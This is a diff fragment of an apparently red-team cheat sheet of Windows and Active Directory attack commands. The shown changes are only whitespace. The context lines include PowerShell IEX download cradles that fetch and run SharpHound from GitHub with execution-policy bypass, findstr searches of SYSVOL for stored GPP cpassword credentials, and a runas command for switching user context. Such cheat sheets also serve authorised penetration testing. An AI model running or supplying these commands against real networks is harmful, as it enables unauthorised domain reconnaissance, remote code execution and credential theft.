@@ -32,9 +32,9 @@ powershell.exe -exec Bypass -noexit -C "IEX (New-Object Net.WebClient).DownloadS
 ### Invoke-Bloodhound
 powershell.exe -exec Bypass -C "IEX(New-Object Net.Webclient).DownloadString('https://raw.githubusercontent.com/BloodHoundAD/BloodHound/master/Ingestors/SharpHound.ps1');Invoke-BloodHound"
 
-### Find GPP Passwords in SYSVOL
+### Find GPP Passwords in SYSVOL  
 findstr /S cpassword $env:logonserver\sysvol\*.xml  
-findstr /S cpassword %logonserver%\sysvol\*.xml (cmd.exe)
+findstr /S cpassword %logonserver%\sysvol\*.xml (cmd.exe)  
 
 ### Run Powershell prompt as a different user, without loading profile to the machine [replace DOMAIN and USER]
 runas /user:DOMAIN\USER /noprofile powershell.exe
